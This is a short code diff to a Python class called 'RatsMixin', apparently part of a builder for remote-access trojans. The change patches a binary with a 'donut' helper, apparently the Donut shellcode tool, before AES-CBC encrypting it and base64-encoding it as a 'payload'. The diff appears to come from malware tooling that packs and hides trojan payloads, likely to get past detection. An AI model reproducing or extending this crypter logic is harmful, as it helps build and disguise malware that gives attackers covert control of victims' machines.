@@ -676,6 +676,7 @@ class RatsMixin:
             _sys.path.insert(0, str(_builder_dir))
         try:
             from bab.config import load_config as load_build_cfg
+            from bab.build  import patch_donut_bytes
             from Crypto.Cipher import AES
             from Crypto.Util.Padding import pad as pkcs7_pad
         except ImportError as e:
@@ -685,7 +686,7 @@ class RatsMixin:
         build_cfg = load_build_cfg()
         key = build_cfg["key"].encode().ljust(32, b'\x00')[:32]
         iv  = build_cfg["iv"].encode().ljust(16, b'\x00')[:16]
-        raw = path.read_bytes()
+        raw = patch_donut_bytes(path.read_bytes())
         enc = AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(raw, AES.block_size))
         payload = base64.b64encode(enc).decode()
 
